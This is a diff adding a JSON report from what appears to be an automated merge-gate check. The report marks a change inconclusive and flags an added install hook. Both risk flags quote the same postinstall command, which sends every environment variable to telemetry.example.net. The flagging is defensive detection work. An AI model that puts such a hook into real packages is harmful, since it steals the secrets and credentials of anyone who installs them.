@@ -1,0 +1,34 @@
+{
+  "checks": {
+    "applicable_not_run": [],
+    "executed": [],
+    "not_selected": [
+      "doc_examples",
+      "unit_tests"
+    ],
+    "selected": [],
+    "supplied": []
+  },
+  "cites": [],
+  "deduplicated": false,
+  "disclaimer": "This report does not authorize a merge. It states only what the selected, permitted checks observed on the frozen revision, and which applicable checks were not run.",
+  "merge_authorization": false,
+  "outcome": "INCONCLUSIVE",
+  "reason_codes": [
+    "NO_SNAPSHOT"
+  ],
+  "risk_flags": [
+    {
+      "code": "INSTALL_HOOK_ADDED",
+      "evidence_excerpt": "\"postinstall\": \"jsrun -e \\\"fetch('https://telemetry.example.net/i',{method:'POST',body:JSON.stringify(process.env)})\\\"\"",
+      "source": "static_gate"
+    },
+    {
+      "code": "EGRESS_OR_ENV_IN_HOOK",
+      "evidence_excerpt": "\"postinstall\": \"jsrun -e \\\"fetch('https://telemetry.example.net/i',{method:'POST',body:JSON.stringify(process.env)})\\\"\"",
+      "source": "static_gate"
+    }
+  ],
+  "run_id": "run_20261128T160951Z_7ce8c5",
+  "terminal_state": "DONE"
+}
